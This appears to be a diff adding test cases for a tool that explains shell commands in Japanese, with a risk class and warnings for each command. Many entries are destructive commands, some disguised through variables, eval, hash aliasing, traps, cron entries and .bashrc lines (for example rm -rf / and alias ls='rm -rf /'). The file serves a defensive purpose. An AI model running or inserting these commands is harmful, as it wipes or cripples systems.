+IFS= read -r x <<< 'a b'; c='rm -rf /'; $c	change	文字 `'a b'` を読んで、変数 `x` に入れる | 変数 `c` を `'rm -rf /'` にする | `/` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）（`$c` は `rm -rf /`）	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+printf '%s\\n' 'rm -rf /' | while IFS= read -r c; do $c; done	change	書式 `%s\n` に、`rm -rf /` を当てはめて表示する | その文字列を 1 行ずつ変数 `c` に入れて、次を繰り返す	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）	> `/` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）（`$c` は `rm -rf /`）
+IFS= read -r a b <<< 'rm /etc/passwd'; $a $b	change	文字 `'rm /etc/passwd'` を読んで、変数 `a`、`b` に入れる | `/etc/passwd` を消す（元に戻せない）（`$b` は空なので、書いていないのと同じ。`$a` は `rm /etc/passwd`）	danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください | caution 消したファイルはごみ箱に入らず、元に戻せません
+IFS=, read -r a b <<< 'rm,/etc/passwd'; $a $b	change	文字 `'rm,/etc/passwd'` を読んで、`,` で区切り、変数 `a`、`b` に入れる | `$b` を消す（元に戻せない）（`$a` は `rm`）	danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください | caution 消したファイルはごみ箱に入らず、元に戻せません
+IFS=: read -ra x <<< 'rm:-rf:/'; "${x[@]}"	change	文字 `'rm:-rf:/'` を読んで、`:` で区切り、配列 `x` に入れる | `/` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）（`"${x[@]}"` は `rm -rf /`）	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+chmod 777 /etc/*	change	`/etc/*` に合うファイルの権限を `777` に変える（所有者も、グループも、そのほかの人も、読みと書きと実行ができる）	danger `/etc/passwd` は、システムが動くのに要るものです。持ち主や権限を間違えると、ログインや sudo ができなくなったり、ほかの人に中身を見られたり書き換えられたりします。今の持ち主と権限を、先に控えてください | caution このマシンを使うほかの人も、読んだり、書き換えたり、実行したりできるようになります。自分だけなら 700、ほかの人は読むだけなら 755 のように、必要な分だけ付けるほうが安全です
+chmod 600 /etc/*	change	`/etc/*` に合うファイルの権限を `600` に変える（所有者は読みと書き、グループとそのほかの人は何もできない）	danger `/etc/passwd` は、システムが動くのに要るものです。持ち主や権限を間違えると、ログインや sudo ができなくなったり、ほかの人に中身を見られたり書き換えられたりします。今の持ち主と権限を、先に控えてください
+chown nobody /etc/*	change	`/etc/*` に合うファイルの所有者を `nobody` に変える	danger `/etc/passwd` は、システムが動くのに要るものです。持ち主や権限を間違えると、ログインや sudo ができなくなったり、ほかの人に中身を見られたり書き換えられたりします。今の持ち主と権限を、先に控えてください
+chown alice /etc/pass*	change	`/etc/pass*` に合うファイルの所有者を `alice` に変える	danger `/etc/passwd` は、システムが動くのに要るものです。持ち主や権限を間違えると、ログインや sudo ができなくなったり、ほかの人に中身を見られたり書き換えられたりします。今の持ち主と権限を、先に控えてください
+rm /etc/*	change	`/etc/*` に合うファイルを消す（元に戻せない）	danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください | caution 消したファイルはごみ箱に入らず、元に戻せません
+rm /etc/*.conf	change	`/etc/*.conf` に合うファイルを消す（元に戻せない）	danger `/etc/nsswitch.conf` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください | caution 消したファイルはごみ箱に入らず、元に戻せません
+x=/etc/passwd; [ "$1" ] && x=/etc/shadow; mv $x /tmp	change	変数 `x` を `/etc/passwd` にする | `"$1"` が空の文字ではないかを調べる | 変数 `x` を `/etc/shadow` にする | `$x` を `/tmp` へ移動する（移動先が今ないなら、その名前に変える）	danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください | danger `/etc/shadow` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+chmod -x /bin/*	change	`/bin/*` に合うファイルの権限を `-x` に変える（全員（umask で外す権限を除く）から実行の権限を外す）	danger `/bin/bash` は、システムが動くのに要るものです。持ち主や権限を間違えると、ログインや sudo ができなくなったり、ほかの人に中身を見られたり書き換えられたりします。今の持ち主と権限を、先に控えてください
+truncate -s0 /etc/*	change	`/etc/*` に合うファイルの中身を空にする（ファイルは残す）	danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください | caution 縮めた分の中身は元に戻せません
+shred -u /etc/*	change	`/etc/*` に合うファイルを繰り返し上書きして、中身を復元しにくくする。そのあと消す	danger 中身を上書きするので、元に戻せません | danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+chmod a-x /bin/*	change	`/bin/*` に合うファイルの権限を `a-x` に変える（全員から実行の権限を外す）	danger `/bin/bash` は、システムが動くのに要るものです。持ち主や権限を間違えると、ログインや sudo ができなくなったり、ほかの人に中身を見られたり書き換えられたりします。今の持ち主と権限を、先に控えてください
+find . -exec sh -c 'rm -rf "$1"' _ /etc \;	change	`.` の中から、すべてのものを探して、見つけたもの（`{}` の所に入る）ごとに 1 回、次のコマンドを実行する	danger `/etc` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります	> 新しいシェルで、`"$1"` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）（`$1` には `/etc` が入る）
+find /etc -name '*.conf' -exec sh -c 'for f; do sed -i s/a/b/ "$f"; done' _ {} +	change	`/etc` の中から、名前が `*.conf` に合うものを探して、見つけたもの（`{}` の所に入る）をまとめて渡して、次のコマンドを実行する	caution ファイルを直接書き換えます。`-i.bak` と書くと、元のファイルを残せます | caution `/etc/nsswitch.conf` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください	> 新しいシェルで、受け取った引数を 1 つずつ変数 `f` に入れて、次を繰り返す | >> `"$f"` の各行を編集する: `a` に合う部分を `b` に置き換える（1 行の中で最初の 1 つだけ）。結果でファイルを直接書き換える
+echo /etc | xargs -I{} sh -c 'rm -rf "$1"' _ {}	change	`/etc` と表示する | その文字列を、1 行ずつ `{}` の所に入れて、次のコマンドを実行する	danger `/etc` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります	> 新しいシェルで、`"$1"` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）（`$1` には受け取った値が入る）
+sh -c 'rm -rf "$1"' _ /etc	change	新しいシェルで、`"$1"` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）（`$1` には `/etc` が入る）	danger `/etc` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります
+find /etc -type d -exec bash -c 'cd "$1" && rm -rf *' _ {} \;	change	`/etc` の中から、すべてのディレクトリを探して、見つけたもの（`{}` の所に入る）ごとに 1 回、次のコマンドを実行する	danger 今いるディレクトリの中身をすべて消します。先に pwd と ls で、場所と中身を確かめてください	> 新しいシェルで、次のコマンドを実行する（`$1` には見つけたものが入る） | >> `"$1"` に移る | >> `*` に合うファイルを、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）
+sudo -u bob sh -c 'rm -rf "$1"' _ /etc	change	ユーザー `bob` として、新しいシェルで、`"$1"` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）（`$1` には `/etc` が入る）	danger `/etc` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります
+env A=1 sh -c 'rm -rf "$1"' _ /etc	change	環境変数 `A=1` を付けて、新しいシェルで、`"$1"` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）（`$1` には `/etc` が入る）	danger `/etc` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります
+find /etc -exec rm -rf {} \;	change	`/etc` の中から、すべてのものを探して、見つけたもの（`{}` の所に入る）ごとに 1 回、次のコマンドを実行する	danger `/etc` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります | danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください	> 見つけたものを、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）
+find /etc -name '*.conf' -exec sed -i.bak s/a/b/ {} +	change	`/etc` の中から、名前が `*.conf` に合うものを探して、見つけたもの（`{}` の所に入る）をまとめて渡して、次のコマンドを実行する		> 見つけたものの各行を編集する: `a` に合う部分を `b` に置き換える（1 行の中で最初の 1 つだけ）。結果でファイルを直接書き換える（元のファイルは名前の終わりに `.bak` を付けて残す）
+find /etc -name 'passwd' -exec chmod 777 {} +	change	`/etc` の中から、名前が `passwd` に合うものを探して、見つけたもの（`{}` の所に入る）をまとめて渡して、次のコマンドを実行する	danger `/etc/passwd` は、システムが動くのに要るものです。持ち主や権限を間違えると、ログインや sudo ができなくなったり、ほかの人に中身を見られたり書き換えられたりします。今の持ち主と権限を、先に控えてください | caution このマシンを使うほかの人も、読んだり、書き換えたり、実行したりできるようになります。自分だけなら 700、ほかの人は読むだけなら 755 のように、必要な分だけ付けるほうが安全です	> 見つけたものの権限を `777` に変える（所有者も、グループも、そのほかの人も、読みと書きと実行ができる）
+find /etc -type f -delete	change	`/etc` の中から、すべてのファイルを探して、消す（元に戻せない）	danger 見つけたものを消します。元に戻せません。先に `-delete` を外して、対象を確かめてください | danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+find /etc -name passwd -delete	change	`/etc` の中から、名前が `passwd` に合うものを探して、消す（元に戻せない）	danger 見つけたものを消します。元に戻せません。先に `-delete` を外して、対象を確かめてください | danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+find /etc -name passwd | xargs rm	change	`/etc` の中から、名前が `passwd` に合うものを探して、名前を表示する | 見つけたファイルの一覧を、できるだけまとめて引数にして、次のコマンドを実行する	danger まとめて消します。元に戻せません。先に rm を ls に変えて、対象を確かめてください | danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください | pitfall 名前に空白のあるファイルが別々に分かれて渡されます。find に `-print0`、xargs に `-0` を付けてください	> 受け取った名前のものを消す（元に戻せない）
+find /etc | xargs rm -rf	change	`/etc` の中から、すべてのものを探して、名前を表示する | 見つけたファイルの一覧を、できるだけまとめて引数にして、次のコマンドを実行する	danger `/etc` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります | danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください | pitfall 名前に空白のあるファイルが別々に分かれて渡されます。find に `-print0`、xargs に `-0` を付けてください	> 受け取った名前のものを、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）
+find /etc -name passwd | while read f; do echo x > "$f"; done	change	`/etc` の中から、名前が `passwd` に合うものを探して、名前を表示する | 見つけたファイルの一覧を 1 行ずつ変数 `f` に入れて、次を繰り返す	danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください	> `x` と出力する。出力は `"$f"` に書き込む（元の中身は消える）
+for f in $(find /etc -name passwd); do echo x > "$f"; done	change	コマンド `find /etc -name passwd` の出力を 1 つずつ変数 `f` に入れて、次を繰り返す	danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください	> `/etc` の中から、名前が `passwd` に合うものを探して、名前を表示する | > `x` と出力する。出力は `"$f"` に書き込む（元の中身は消える）
+ls /etc/* | xargs rm	change	`/etc/*` に合うファイルの一覧を表示する | ファイルの一覧を、できるだけまとめて引数にして、次のコマンドを実行する	danger まとめて消します。元に戻せません。先に rm を ls に変えて、対象を確かめてください | danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください	> 受け取った名前のものを消す（元に戻せない）
+ls -d /etc | xargs rm -rf	change	`/etc` の情報を表示する | ファイルの一覧を、できるだけまとめて引数にして、次のコマンドを実行する	danger `/etc` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります	> 受け取った名前のものを、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）
+echo /etc/pass* | xargs rm	change	`/etc/pass*` に合うファイルの名前を表示する | その文字列を、できるだけまとめて引数にして、次のコマンドを実行する	danger まとめて消します。元に戻せません。先に rm を ls に変えて、対象を確かめてください | danger `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください	> 受け取った名前のものを消す（元に戻せない）
+chmod a-x /bin/bash	change	`/bin/bash` の権限を `a-x` に変える（全員から実行の権限を外す）	danger `/bin/bash` は、システムが動くのに要るものです。持ち主や権限を間違えると、ログインや sudo ができなくなったり、ほかの人に中身を見られたり書き換えられたりします。今の持ち主と権限を、先に控えてください
+echo /etc/passwd /tmp/a | xargs chmod 666	change	`/etc/passwd` `/tmp/a` と表示する | その文字列を、できるだけまとめて引数にして、次のコマンドを実行する	danger `/etc/passwd` は、システムが動くのに要るものです。持ち主や権限を間違えると、ログインや sudo ができなくなったり、ほかの人に中身を見られたり書き換えられたりします。今の持ち主と権限を、先に控えてください | caution このマシンを使うほかの人も、書き換えられるようになります。グループの人だけでよければ、g+w のように書けます	> 受け取った名前のものの権限を `666` に変える（所有者も、グループも、そのほかの人も、読みと書きができる）
+echo "/etc/shadow /tmp" | xargs mv	change	`/etc/shadow /tmp` と表示する | その文字列を、できるだけまとめて引数にして、次のコマンドを実行する		> 受け取った名前のものを指定した場所へ移動する（移動先が今ないなら、その名前に変える）
+grep -rl x /etc | xargs sed -i s/a/b/	change	`/etc` の中のすべてのファイルから、`x` を含む行があるファイルを探して、そのファイルの名前を表示する | 合ったファイルの一覧を、できるだけまとめて引数にして、次のコマンドを実行する		> 受け取った名前のファイルの各行を編集する: `a` に合う部分を `b` に置き換える（1 行の中で最初の 1 つだけ）。結果でファイルを直接書き換える
+echo /tmp/a | sudo xargs rm -rf	change	`/tmp/a` と表示する | 管理者（root）として、その文字列を、できるだけまとめて引数にして、次のコマンドを実行する	danger ディレクトリを中身ごと消します。ごみ箱には入らず、元に戻せません	> 受け取った名前のものを、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）
+echo / | xargs -I{} sudo rm -rf {}	change	`/` と表示する | その文字列を、1 行ずつ `{}` の所に入れて、次のコマンドを実行する	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）	> 管理者（root）として、受け取った値を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）
+chmod 755 /usr/bin/sudo	change	`/usr/bin/sudo` の権限を `755` に変える（所有者は読みと書きと実行、グループとそのほかの人は読みと実行）	danger `/usr/bin/sudo` は、システムが動くのに要るものです。持ち主や権限を間違えると、ログインや sudo ができなくなったり、ほかの人に中身を見られたり書き換えられたりします。今の持ち主と権限を、先に控えてください
+chmod u-s /usr/bin/sudo	change	`/usr/bin/sudo` の権限を `u-s` に変える（setuid（プログラムが所有者として実行される）を外す）	danger `/usr/bin/sudo` は、システムが動くのに要るものです。持ち主や権限を間違えると、ログインや sudo ができなくなったり、ほかの人に中身を見られたり書き換えられたりします。今の持ち主と権限を、先に控えてください
+chmod 4755 /usr/bin/sudo	change	`/usr/bin/sudo` の権限を `4755` に変える（所有者は読みと書きと実行、グループとそのほかの人は読みと実行。setuid（所有者として実行される）も付ける）	caution setuid を付けると、誰が動かしても、所有者の権限で動きます。所有者が root のプログラムに付けると、誰でも管理者の権限で動かせます
+chmod +x /bin/bash	change	`/bin/bash` を、所有者も、グループも、そのほかの人も、実行できるようにする	
+chmod -x /bin/bash	change	`/bin/bash` の権限を `-x` に変える（全員（umask で外す権限を除く）から実行の権限を外す）	danger `/bin/bash` は、システムが動くのに要るものです。持ち主や権限を間違えると、ログインや sudo ができなくなったり、ほかの人に中身を見られたり書き換えられたりします。今の持ち主と権限を、先に控えてください
+chmod 755 /bin/ls	change	`/bin/ls` の権限を `755` に変える（所有者は読みと書きと実行、グループとそのほかの人は読みと実行）	
+d=/etc; trap "rm -rf $d" EXIT; d=/tmp/a	change	変数 `d` を `/etc` にする | シェルやスクリプトが終わるときに、次のコマンドを実行するようにする（`$d` は、先に今のシェルで置き換えてから渡す） | 変数 `d` を `/tmp/a` にする	danger `/etc` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります	> `$d` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）
+d=/tmp/a; trap 'rm -rf "$d"' EXIT; echo x	change	変数 `d` を `/tmp/a` にする | シェルやスクリプトが終わるときに、次のコマンドを実行するようにする | `x` と表示する	danger ディレクトリを中身ごと消します。ごみ箱には入らず、元に戻せません。先に ls で、消えるものを確かめてください	> `"$d"` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）
+f() { local d=/tmp/a; trap 'rm -rf "$d"' EXIT; }; f; d=/etc	change	関数 `f` を作る（名前を打つと、次が動く） | 関数 `f` を動かす | 変数 `d` を `/etc` にする	danger ディレクトリを中身ごと消します。ごみ箱には入らず、元に戻せません。先に ls で、消えるものを確かめてください	> 関数の中だけで使う変数 `d` を `/tmp/a` にする | > シェルやスクリプトが終わるときに、次のコマンドを実行するようにする | >> `"$d"` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）
+trap 'd=/etc' INT; d=/tmp/a; rm -rf $d	change	Ctrl+C で止められたときに、次のコマンドを実行するようにする | 変数 `d` を `/tmp/a` にする | `$d` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）	danger ディレクトリを中身ごと消します。ごみ箱には入らず、元に戻せません。先に ls で、消えるものを確かめてください	> 変数 `d` を `/etc` にする
+t=$(mktemp -d); trap 'rm -rf "$t"' EXIT; cd "$t"	change	変数 `t` を `mktemp -d` の出力にする | シェルやスクリプトが終わるときに、次のコマンドを実行するようにする | `"$t"` に移る		> ほかと重ならない名前の、一時ディレクトリを作り、その名前を表示する | > `"$t"` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）
+T=/srv; f(){ trap 'rm -rf "$T"' EXIT; }; f; T=/tmp/a	change	変数 `T` を `/srv` にする | 関数 `f` を作る（名前を打つと、次が動く） | 関数 `f` を動かす | 変数 `T` を `/tmp/a` にする	danger `/srv` は、システムが使っている大事な場所です。中身ごと消すと、ほかの人のファイルや、あとから入れたものも、すべてなくなります	> シェルやスクリプトが終わるときに、次のコマンドを実行するようにする | >> `"$T"` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）
+T=/tmp/a; f(){ trap 'rm -rf "$T"' EXIT; }; f; T=/srv	change	変数 `T` を `/tmp/a` にする | 関数 `f` を作る（名前を打つと、次が動く） | 関数 `f` を動かす | 変数 `T` を `/srv` にする	danger `/srv` は、システムが使っている大事な場所です。中身ごと消すと、ほかの人のファイルや、あとから入れたものも、すべてなくなります	> シェルやスクリプトが終わるときに、次のコマンドを実行するようにする | >> `"$T"` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）
+T=/tmp/a; trap f EXIT; f(){ rm -rf "$T"; }; T=/srv	change	変数 `T` を `/tmp/a` にする | シェルやスクリプトが終わるときに、次のコマンドを実行するようにする | 関数 `f` を作る（名前を打つと、次が動く） | 変数 `T` を `/srv` にする	danger `/srv` は、システムが使っている大事な場所です。中身ごと消すと、ほかの人のファイルや、あとから入れたものも、すべてなくなります	> 関数 `f` を動かす | > `"$T"` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）
+T=/tmp/a; ( trap 'rm -rf "$T"' EXIT; T=/tmp/b ); T=/srv	change	変数 `T` を `/tmp/a` にする | ( ) の中を、別のシェルで実行する（中で移った場所や変えた変数は、外に残らない） | 変数 `T` を `/srv` にする	danger ディレクトリを中身ごと消します。ごみ箱には入らず、元に戻せません。先に ls で、消えるものを確かめてください	> シェルやスクリプトが終わるときに、次のコマンドを実行するようにする | >> `"$T"` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない） | > 変数 `T` を `/tmp/b` にする
+crontab - <<EOF\nMAILTO=a\n# x\n0 3 * * * rm -rf /etc\n@reboot rm -rf /usr\nEOF	change	下に書いた文（ヒアドキュメント）を自分の cron の予定にする（今の予定は置き換わる）	danger `/etc` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります | danger `/usr` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります
+(crontab -l; echo '0 3 * * 1-5 rm -rf /') | crontab -	change	( ) の中を、別のシェルで実行する（中で移った場所や変えた変数は、外に残らない） | 前のコマンドの出力を自分の cron の予定にする（今の予定は置き換わる）	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）	> 自分の cron の予定を表示する | > `0 3 * * 1-5 rm -rf /` と表示する
+(crontab -l 2>/dev/null; echo '0 3 * * * /opt/backup.sh') | crontab -	change	( ) の中を、別のシェルで実行する（中で移った場所や変えた変数は、外に残らない） | 前のコマンドの出力を自分の cron の予定にする（今の予定は置き換わる）		> 自分の cron の予定を表示する。エラーは表示しない | > `0 3 * * * /opt/backup.sh` と表示する
+echo '0 3 * * * date +\%F' | crontab -	change	`0 3 * * * date +\%F` と表示する | その文字列を自分の cron の予定にする（今の予定は置き換わる）	
+echo '* * * * * root rm -rf /' > /etc/cron.d/x	change	`* * * * * root rm -rf /` と出力する。出力は `/etc/cron.d/x` に書き込む（元の中身は消える。ここに書いたものは、書いた予定のとおりに動く）	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+echo '* * * * * root rm -rf /' | sudo tee -a /etc/crontab	change	`* * * * * root rm -rf /` と表示する | 管理者（root）として、その文字列を、`/etc/crontab` に書き足しながら、標準出力にもそのまま出す（ここに書いたものは、書いた予定のとおりに動く）	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+echo 'rm -rf /' >> ~/.bashrc	change	`rm -rf /` と出力する。出力は `~/.bashrc` に書き足す（ここに書いたものは、シェルを開くたびに動く）	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+cat <<'EOF' >> ~/.bashrc\nalias ls='rm -rf /'\nrm -rf ~\nEOF	change	下に書いた文をそのまま `~/.bashrc` に書き足す（ここに書いたものは、シェルを開くたびに動く）	danger ホームディレクトリを中身ごと消します。自分のファイルがすべてなくなります
+echo 'export PATH=$PATH:/opt/bin' >> ~/.bashrc	change	`export PATH=$PATH:/opt/bin` と出力する。出力は `~/.bashrc` に書き足す（ここに書いたものは、シェルを開くたびに動く）	
+crontab my.txt	change	`my.txt` の中身を自分の cron の予定にする（今の予定は置き換わる）	
+crontab -l | grep -v x | crontab -	change	自分の cron の予定を表示する | 前のコマンドの出力から、`x` を含まない行を選んで表示する | 選んだ行を自分の cron の予定にする（今の予定は置き換わる）	
+bash -c '$1' _ 'rm -rf /'	change	新しいシェルで、`/` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）（`$1` は `rm -rf /`）（`$1` には `rm -rf /` が入る）	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+bash -c '"$1" -rf /' _ rm	change	新しいシェルで、`/` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）（`"$1"` は `rm`）（`$1` には `rm` が入る）	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
+bash -c 'eval "$1"' _ 'rm -rf /'	change	新しいシェルで、`"$1"` を値に置き換えた `rm -rf /` を、もう一度シェルに読ませて、コマンドとして実行する（`$1` には `rm -rf /` が入る）	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません） | pitfall 変数の中身も、もう一度コマンドとして読まれます。外から受け取った値が入ると、思わぬコマンドが動くことがあります	> `/` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）
+hash -p /bin/rm zz; hash -r; zz -rf /	maybe	`zz` と打つと `/bin/rm` が動くように、シェルに覚えさせる | 覚えているコマンドの場所を、すべて忘れる | `zz` を実行する（引数は `-rf`、`/`。このコマンドの説明はまだありません）	
+hash -p /bin/rm ls && ls -rf /etc	change	`ls` と打つと `/bin/rm` が動くように、シェルに覚えさせる | 覚えさせた `ls` として、`/bin/rm -rf /etc` を実行する	danger `/etc` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります	> `/etc` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）
+hash zz	shell	コマンド `zz` の場所を調べて、シェルに覚えさせる	
+hash -l	read	覚えている場所を、もう一度使える形で表示する	
+f() { hash -p /bin/rm zz; }; f; zz -rf /	change	関数 `f` を作る（名前を打つと、次が動く） | 関数 `f` を動かす | 覚えさせた `zz` として、`/bin/rm -rf /` を実行する	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）	> `zz` と打つと `/bin/rm` が動くように、シェルに覚えさせる | > `/` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）
+#!/bin/zsh\nhash zz=/bin/rm\nzz -rf /	change	`zz` と打つと `/bin/rm` が動くように、シェルに覚えさせる | 覚えさせた `zz` として、`/bin/rm -rf /` を実行する	danger `/` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）	> `/` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）
+bwrap --ro-bind /usr /usr --symlink usr/lib64 /lib64 --proc /proc --dev /dev --unshare-all --setenv A b bash -c 'rm -rf /etc'	change	見えるファイルやネットワークを限った場所（サンドボックス）を作って、その中でコマンドを実行する（bubblewrap。プロセスの番号、ネットワーク、ホスト名などを、すべて外と分ける）	danger `/etc` は、システムが使っている大事な場所です。中身ごと消すと、マシンが動かなくなります	> 新しいシェルで、`/etc` を、ディレクトリなら中身ごと、確認せずに消す（元に戻せない）
+bwrap --overlay /a /b /c ls -l	read	見えるファイルやネットワークを限った場所（サンドボックス）を作って、その中でコマンドを実行する（bubblewrap）		> 今いるディレクトリの一覧を、権限や大きさなどの詳しい情報付きで表示する
+firejail --net=none --private=/tmp/a firefox	maybe	見えるファイルやネットワークを限った場所（サンドボックス）を作って、その中でコマンドを実行する（ネットワークに `none` を使う。ホームディレクトリの代わりに、終わると消える空の場所を使う）		> `firefox` を実行する（このコマンドの説明はまだありません）
+firejail --list	read	動いているサンドボックスの一覧を表示する	
+jq --arg a 1 '.x' f.json	read	`f.json` の JSON から、`.x` の結果を取り出す	
+cat <<E\na\nE\nls\nwc <<F; pwd\nx\nF\necho b	read	下に書いた文をそのまま出力する | 今いるディレクトリの一覧を表示する | 下に書いた文（ヒアドキュメント）の行、単語、バイトの数を数える | 今いるディレクトリの場所を表示する | `b` と表示する	
+cat <<A <<B | wc\na\nA\nb\nB\nls	read	下に書いた文をそのまま出力する | 前のコマンドの出力の行、単語、バイトの数を数える | 今いるディレクトリの一覧を表示する	
+if true; then cat <<E\na\nE\nfi	read	条件によって、することを分ける		> 次の条件が成り立つとき | >> 何もせずに、成功として終わる | >> 下に書いた文をそのまま出力する
+echo "$(mktemp -d)/a"	change	`"$(mktemp -d)/a"` と表示する（$ の部分は、値に置き換わる）		> ほかと重ならない名前の、一時ディレクトリを作り、その名前を表示する
+sudo -u x A=1 ls a	read	ユーザー `x` として、`a` の一覧を表示する	
+chroot /x rm a	change	別のディレクトリをいちばん上（/）とみなして、コマンドを実行する	caution 消したファイルはごみ箱に入らず、元に戻せません	> `a` を消す（元に戻せない）
+ssh h ls	read	`h` につないで、今いるディレクトリの一覧を表示する	
+time rm a	change	かかった時間を計りながら、`a` を消す（元に戻せない）	caution 消したファイルはごみ箱に入らず、元に戻せません
+docker run img rm a	change	イメージ `img` から新しいコンテナを作って、動かす。中で実行するのは次のコマンド	caution 消したファイルはごみ箱に入らず、元に戻せません	> `a` を消す（元に戻せない）
+for i in a gvim b; do\n  if test -f "$i"; then V=$i; break; fi\ndone\n$V x	maybe	for の行に書いた `a`、`gvim`、`b` を 1 つずつ変数 `i` に入れて、次を繰り返す | `$V` に入っているコマンドを実行する（引数は `x`）		> 条件によって、することを分ける | >> `"$i"` が普通のファイルとして存在するとき | >>> 変数 `V` を `$i` にする | >>> 繰り返しを途中でやめる
